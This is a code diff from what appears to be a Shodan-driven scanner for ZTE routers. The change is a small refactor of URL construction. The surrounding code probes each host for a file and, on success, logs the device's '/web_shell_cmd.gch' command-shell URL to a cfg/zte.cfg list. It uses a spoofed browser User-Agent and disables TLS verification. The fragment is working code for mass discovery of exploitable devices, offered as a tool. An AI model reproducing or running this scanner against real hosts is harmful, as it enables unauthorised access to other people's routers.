@@ -21,7 +21,7 @@ import os
 import sys
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-from common import get_api_key, open_output
+from common import get_api_key, http_url, open_output
 
 # Optionally hardcode your Shodan API key here, or leave empty to use $SHODAN_API_KEY
 API_KEY = ""
@@ -40,14 +40,14 @@ def grab_file (IP,PORT,FILE):
 	print ("[*] Testing: "+IP+" on Port: "+PORT+"[*]\n")
 	try:
 		
-		URL = "http://"+IP+":"+PORT+""+FILE+""
+		URL = http_url(IP, PORT, FILE)
 		
 		headers = {"User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:54.0) Gecko/20100101 Firefox/54.0","Connection":"close","Accept-Language":"en-US,en;q=0.5","Accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8","Upgrade-Insecure-Requests":"1"}
 		response = session.get(URL, headers=headers, timeout=15, verify=False)
 		result = response.text
 		if response.status_code == 200:
 			text_file = open_output("cfg/zte.cfg", "a")
-			text_file.write("http://"+IP+":"+PORT+"/web_shell_cmd.gch\n")
+			text_file.write(http_url(IP, PORT)+"/web_shell_cmd.gch\n")
 			text_file.close()
 			print ("[*] zte... Found [*]\n")
 			print (result)
